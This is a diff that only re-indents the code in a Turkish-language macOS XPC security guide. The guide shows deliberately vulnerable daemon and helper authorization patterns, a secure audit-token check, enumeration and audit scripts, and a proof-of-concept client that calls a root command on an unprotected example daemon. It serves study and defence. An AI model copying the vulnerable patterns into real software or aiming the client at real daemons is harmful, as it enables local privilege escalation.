@@ -14,12 +14,12 @@
 ### Mimari
 ```
 Client Process (user context)
-↓ NSXPCConnection / xpc_connection_create_mach_service()
-↓ Mach message via launchd
+    ↓ NSXPCConnection / xpc_connection_create_mach_service()
+    ↓ Mach message via launchd
 Daemon Process (root context)
-↓ Receives XPC message
-↓ (Should verify client identity / entitlements)
-↓ Performs privileged operation
+    ↓ Receives XPC message
+    ↓ (Should verify client identity / entitlements)
+    ↓ Performs privileged operation
 ```
 ## Enumeration
 
@@ -27,7 +27,7 @@ Daemon Process (root context)
 ```bash
 # Find all LaunchDaemons with MachServices
 find /Library/LaunchDaemons /System/Library/LaunchDaemons -name "*.plist" -exec sh -c '
-plutil -p "{}" 2>/dev/null | grep -q "MachServices" && echo "{}"
+  plutil -p "{}" 2>/dev/null | grep -q "MachServices" && echo "{}"
 ' \; 2>/dev/null
 
 # List active Mach services
@@ -72,53 +72,53 @@ XPC services içindeki en yaygın güvenlik açığı sınıfı **yetersiz istem
 ```objc
 // VULNERABLE — daemon accepts any connection
 - (BOOL)listener:(NSXPCListener *)listener
-shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
-newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(MyProtocol)];
-newConnection.exportedObject = self;
-[newConnection resume];
-return YES; // No verification!
+    shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
+    newConnection.exportedInterface = [NSXPCInterface interfaceWithProtocol:@protocol(MyProtocol)];
+    newConnection.exportedObject = self;
+    [newConnection resume];
+    return YES; // No verification!
 }
 ```
 ### Güvenlik Açığı İçeren Örüntü: PID-Based Verification (Race Condition)
 ```objc
 // VULNERABLE — PID can be reused between check and use
 - (BOOL)listener:(NSXPCListener *)listener
-shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
-pid_t pid = newConnection.processIdentifier;
-// Attacker can win race: spawn legitimate process → get PID → kill it → exploit process reuses PID
-if ([self isAuthorizedPID:pid]) {
-[newConnection resume];
-return YES;
-}
-return NO;
+    shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
+    pid_t pid = newConnection.processIdentifier;
+    // Attacker can win race: spawn legitimate process → get PID → kill it → exploit process reuses PID
+    if ([self isAuthorizedPID:pid]) {
+        [newConnection resume];
+        return YES;
+    }
+    return NO;
 }
 ```
 ### Güvenli Pattern: Audit Token Doğrulaması
 ```objc
 // SECURE — Uses audit token which cannot be spoofed
 - (BOOL)listener:(NSXPCListener *)listener
-shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
-audit_token_t token = newConnection.auditToken;
-
-// Verify code signature via audit token
-SecCodeRef code = NULL;
-NSDictionary *attributes = @{(__bridge NSString *)kSecGuestAttributeAudit:
-[NSData dataWithBytes:&token length:sizeof(token)]};
-SecCodeCopyGuestWithAttributes(NULL, (__bridge CFDictionaryRef)attributes,
-kSecCSDefaultFlags, &code);
-
-// Verify the signature matches expected signing identity
-SecRequirementRef requirement = NULL;
-SecRequirementCreateWithString(
-CFSTR("identifier \"com.apple.expected\" and anchor apple"),
-kSecCSDefaultFlags, &requirement);
-
-OSStatus status = SecCodeCheckValidity(code, kSecCSDefaultFlags, requirement);
-if (status == errSecSuccess) {
-[newConnection resume];
-return YES;
-}
-return NO;
+    shouldAcceptNewConnection:(NSXPCConnection *)newConnection {
+    audit_token_t token = newConnection.auditToken;
+    
+    // Verify code signature via audit token
+    SecCodeRef code = NULL;
+    NSDictionary *attributes = @{(__bridge NSString *)kSecGuestAttributeAudit: 
+        [NSData dataWithBytes:&token length:sizeof(token)]};
+    SecCodeCopyGuestWithAttributes(NULL, (__bridge CFDictionaryRef)attributes, 
+                                   kSecCSDefaultFlags, &code);
+    
+    // Verify the signature matches expected signing identity
+    SecRequirementRef requirement = NULL;
+    SecRequirementCreateWithString(
+        CFSTR("identifier \"com.apple.expected\" and anchor apple"), 
+        kSecCSDefaultFlags, &requirement);
+    
+    OSStatus status = SecCodeCheckValidity(code, kSecCSDefaultFlags, requirement);
+    if (status == errSecSuccess) {
+        [newConnection resume];
+        return YES;
+    }
+    return NO;
 }
 ```
 ## Saldırı: Korumasız XPC Services'e Bağlanma
@@ -131,28 +131,28 @@ return NO;
 @end
 
 int main(void) {
-@autoreleasepool {
-NSXPCConnection *conn = [[NSXPCConnection alloc]
-initWithMachServiceName:@"com.example.vulndaemon"
-options:NSXPCConnectionPrivileged];
-
-conn.remoteObjectInterface = [NSXPCInterface
-interfaceWithProtocol:@protocol(VulnDaemonProtocol)];
-
-[conn resume];
-
-id<VulnDaemonProtocol> proxy = [conn remoteObjectProxyWithErrorHandler:^(NSError *error) {
-NSLog(@"Connection error: %@", error);
-}];
-
-// If the daemon doesn't verify our identity, this works:
-[proxy runCommandAsRoot:@"id" withReply:^(NSString *result) {
-NSLog(@"Result: %@", result);
-// Output: uid=0(root)
-}];
-
-[[NSRunLoop currentRunLoop] run];
-}
+    @autoreleasepool {
+        NSXPCConnection *conn = [[NSXPCConnection alloc]
+            initWithMachServiceName:@"com.example.vulndaemon"
+            options:NSXPCConnectionPrivileged];
+        
+        conn.remoteObjectInterface = [NSXPCInterface 
+            interfaceWithProtocol:@protocol(VulnDaemonProtocol)];
+        
+        [conn resume];
+        
+        id<VulnDaemonProtocol> proxy = [conn remoteObjectProxyWithErrorHandler:^(NSError *error) {
+            NSLog(@"Connection error: %@", error);
+        }];
+        
+        // If the daemon doesn't verify our identity, this works:
+        [proxy runCommandAsRoot:@"id" withReply:^(NSString *result) {
+            NSLog(@"Result: %@", result);
+            // Output: uid=0(root)
+        }];
+        
+        [[NSRunLoop currentRunLoop] run];
+    }
 }
 ```
 ## Attack: XPC Object Deserialization
@@ -175,23 +175,23 @@ Sandbox içindeki uygulamalar normalde yalnızca kendi XPC servisleriyle iletiş
 <!-- Entitlement granting mach-lookup exception -->
 <key>com.apple.security.temporary-exception.mach-lookup.global-name</key>
 <array>
-<string>com.apple.system.opendirectoryd.api</string>
-<string>com.apple.SecurityServer</string>
-<string>com.apple.CoreServices.coreservicesd</string>
+    <string>com.apple.system.opendirectoryd.api</string>
+    <string>com.apple.SecurityServer</string>
+    <string>com.apple.CoreServices.coreservicesd</string>
 </array>
 ```
 ### Geniş Kapsamlı İstisnalara Sahip Uygulamaları Bulma
 ```bash
 # Find sandboxed apps with mach-lookup exceptions
 find /Applications -name "*.app" -exec sh -c '
-binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
-[ -f "$binary" ] && {
-ents=$(codesign -d --entitlements - "$binary" 2>&1)
-echo "$ents" | grep -q "mach-lookup" && {
-echo "=== $(basename "$1") ==="
-echo "$ents" | grep -B1 -A10 "mach-lookup"
-}
-}
+  binary="$1/Contents/MacOS/$(defaults read "$1/Contents/Info.plist" CFBundleExecutable 2>/dev/null)"
+  [ -f "$binary" ] && {
+    ents=$(codesign -d --entitlements - "$binary" 2>&1)
+    echo "$ents" | grep -q "mach-lookup" && {
+      echo "=== $(basename "$1") ==="
+      echo "$ents" | grep -B1 -A10 "mach-lookup"
+    }
+  }
 ' _ {} \; 2>/dev/null
 ```
 ### Sandbox Escape Chain
@@ -220,22 +220,22 @@ App (user context) ←→ XPC ←→ Helper (root via launchd)
 
 // VULNERABLE helper pattern:
 - (void)performPrivilegedAction:(NSString *)action
-authorization:(NSData *)authData
-withReply:(void (^)(BOOL))reply {
-AuthorizationRef auth;
-AuthorizationCreateFromExternalForm(
-(AuthorizationExternalForm *)authData.bytes, &auth);
-
-// Only checks if caller has generic admin right
-// But doesn't verify the caller is the app that installed the helper!
-AuthorizationItem item = {kAuthorizationRightExecute, 0, NULL, 0};
-AuthorizationRights rights = {1, &item};
-
-if (AuthorizationCopyRights(auth, &rights, NULL,
-kAuthorizationFlagDefaults, NULL) == errAuthorizationSuccess) {
-// Performs action as root...
-reply(YES);
-}
+                  authorization:(NSData *)authData
+                      withReply:(void (^)(BOOL))reply {
+    AuthorizationRef auth;
+    AuthorizationCreateFromExternalForm(
+        (AuthorizationExternalForm *)authData.bytes, &auth);
+    
+    // Only checks if caller has generic admin right
+    // But doesn't verify the caller is the app that installed the helper!
+    AuthorizationItem item = {kAuthorizationRightExecute, 0, NULL, 0};
+    AuthorizationRights rights = {1, &item};
+    
+    if (AuthorizationCopyRights(auth, &rights, NULL, 
+            kAuthorizationFlagDefaults, NULL) == errAuthorizationSuccess) {
+        // Performs action as root...
+        reply(YES);
+    }
 }
 ```
 ### Zayıf Helper'ları Exploit Etme
@@ -292,25 +292,25 @@ echo "=== XPC Mach Services Security Audit ==="
 
 echo -e "\n[*] Third-party privileged helpers:"
 for helper in /Library/PrivilegedHelperTools/*; do
-[ -f "$helper" ] || continue
-echo "  $helper"
-codesign -dvv "$helper" 2>&1 | grep "Authority\|TeamIdentifier" | sed 's/^/    /'
+  [ -f "$helper" ] || continue
+  echo "  $helper"
+  codesign -dvv "$helper" 2>&1 | grep "Authority\|TeamIdentifier" | sed 's/^/    /'
 done
 
 echo -e "\n[*] Third-party LaunchDaemons with MachServices:"
 for plist in /Library/LaunchDaemons/*.plist; do
-plutil -p "$plist" 2>/dev/null | grep -q "MachServices" && {
-echo "  $plist"
-plutil -p "$plist" | grep -A5 "MachServices" | sed 's/^/    /'
-}
+  plutil -p "$plist" 2>/dev/null | grep -q "MachServices" && {
+    echo "  $plist"
+    plutil -p "$plist" | grep -A5 "MachServices" | sed 's/^/    /'
+  }
 done
 
 echo -e "\n[*] User LaunchAgents with MachServices:"
 for plist in ~/Library/LaunchAgents/*.plist; do
-plutil -p "$plist" 2>/dev/null | grep -q "MachServices" && {
-echo "  $plist"
-plutil -p "$plist" | grep -A5 "MachServices" | sed 's/^/    /'
-}
+  plutil -p "$plist" 2>/dev/null | grep -q "MachServices" && {
+    echo "  $plist"
+    plutil -p "$plist" | grep -A5 "MachServices" | sed 's/^/    /'
+  }
 done
 ```
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
